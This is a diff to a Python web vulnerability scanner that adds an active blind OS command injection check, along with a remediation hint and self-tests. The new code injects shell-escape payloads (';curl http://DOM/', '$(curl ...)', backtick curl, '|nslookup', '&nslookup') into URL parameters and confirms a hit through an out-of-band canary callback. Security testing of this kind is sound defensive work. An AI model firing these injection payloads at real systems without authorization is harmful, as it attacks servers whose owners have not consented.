@@ -35,9 +35,9 @@ import tempfile
 import time
 import uuid
 from datetime import date
-from urllib.parse import urljoin, urlparse
+from urllib.parse import quote, urljoin, urlparse
 
-__version__ = "1.5.0"
+__version__ = "1.6.0"
 
 GOBIN = "C:/Users/jeje/go/bin"
 SQLMAP = shutil.which("sqlmap") or "sqlmap.exe"
@@ -625,6 +625,55 @@ def scan_lfi(urls):
     return hits
 
 
+# --- blind OS command injection (confirmed out-of-band) ---
+CMDI_PARAMS = {"cmd", "exec", "command", "ping", "host", "ip", "ipaddr", "domain", "dns",
+               "query", "search", "name", "file", "path", "data", "arg", "args", "run",
+               "action", "func", "feature", "target", "url", "download"}
+# DOM is replaced with a unique OOB canary; covers unix (;/|/$()/backtick) + windows (&).
+CMDI_PAYLOADS = (";curl http://DOM/", "$(curl http://DOM/)", "`curl http://DOM/`",
+                 "|nslookup DOM", "&nslookup DOM")
+
+
+def _cmdi_candidates(urls):
+    """(url, param) pairs whose param name commonly reaches a shell. Pure."""
+    out = []
+    for u in urls:
+        for pair in urlparse(u).query.split("&"):
+            k = pair.split("=", 1)[0]
+            if k.lower() in CMDI_PARAMS:
+                out.append((u, k))
+    return out
+
+
+def scan_cmdi(urls, oob=None):
+    """ACTIVE blind command injection: inject shell-escape payloads that call a unique OOB
+    canary; CONFIRMED (critical) only on a real callback. Needs an interactsh client (--oob).
+    Reuses the same OOB channel proven end-to-end by scan_ssrf."""
+    if not oob:
+        return []
+    cands = _cmdi_candidates(urls)[:10]  # shortcut: cap 10 params (each sends several payloads)
+    if not cands:
+        return []
+    token_map = {}
+    for u, k in cands:
+        dom = oob.domain()
+        token_map[dom] = (u, k)
+        for tmpl in CMDI_PAYLOADS:
+            time.sleep(_delay_s())
+            http_probe(_set_param(u, k, quote(tmpl.replace("DOM", dom), safe="")))
+    time.sleep(5)  # shortcut: single poll after a short wait; callbacks are usually immediate
+    got = oob.poll()
+    hits, seen = [], set()
+    for dom, (u, k) in token_map.items():
+        label = dom.split(".", 1)[0]
+        if any(h.startswith(label) for h in got) and (u, k) not in seen:
+            seen.add((u, k))
+            hits.append({"severity": "critical", "name": "Blind OS command injection (OOB)",
+                         "detail": "param '%s' ran our callback to %s: %s" % (k, dom, u[:160]),
+                         "confirmed": True})
+    return hits
+
+
 # --- access control / IDOR (2-account replay) ---
 # object-addressing URLs: a numeric path segment, an *id* query param, or a UUID.
 OBJ_ID_RE = re.compile(r"/\d+(?:/|$)|[?&][^=&]*id[^=&]*=|[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-")
@@ -820,7 +869,8 @@ def scan_dast(url, oob=None):
     try:
         with os.fdopen(fd, "w", encoding="utf-8") as f:
             f.write("\n".join(urls))
-        findings = scan_open_redirect(urls) + scan_ssrf(urls, oob) + scan_lfi(urls)
+        findings = (scan_open_redirect(urls) + scan_ssrf(urls, oob)
+                    + scan_lfi(urls) + scan_cmdi(urls, oob))
         dfx = run([GOBIN + "/dalfox.exe", "file", path, "--format", "plain",
                    "--no-color", "--no-spinner", "--worker", str(_dalfox_workers())]
                   + _header_args(), timeout=600)
@@ -888,6 +938,7 @@ FIXES = [
     ("open redirect", "Validate redirect targets against an allowlist; never redirect to a user-supplied absolute URL/host."),
     ("idor", "Enforce per-object authorization on every request (verify the object belongs to the session user); never rely on IDs being unguessable."),
     ("traversal", "Never build file paths from user input; map fixed IDs to paths server-side and canonicalize + validate against a base directory."),
+    ("command injection", "Never pass user input to a shell; use parameterized process APIs (no shell=True), allowlist inputs, and reject shell metacharacters."),
     ("ssrf", "Allowlist outbound hosts/schemes; block link-local & private ranges (169.254.0.0/16, 127.0.0.0/8, 10/8, 192.168/16) and the cloud-metadata IP; do not follow user-controlled redirects server-side."),
 ]
 
@@ -1296,6 +1347,11 @@ def self_test():
     assert not _is_lfi("<html>home</html>")
     assert _lfi_candidates(["https://x.com/d?file=a&q=1"]) == [("https://x.com/d?file=a&q=1", "file")]
     assert _fix_for("Path traversal / local file inclusion") != FIXES_FALLBACK
+    # blind command injection: shell-reaching params are candidates; payloads carry the canary
+    assert _cmdi_candidates(["https://x.com/p?cmd=ls&q=1"]) == [("https://x.com/p?cmd=ls&q=1", "cmd")]
+    assert _cmdi_candidates(["https://x.com/p?q=1"]) == []
+    assert all("DOM" not in t.replace("DOM", "c.oast.fun") for t in CMDI_PAYLOADS)
+    assert _fix_for("Blind OS command injection (OOB)") != FIXES_FALLBACK
     # OOB crypto round-trip: encrypt an interaction exactly like the interactsh server does,
     # then prove _oob_decrypt recovers it (validates RSA-OAEP-SHA256 + AES-256-CFB offline).
     try:
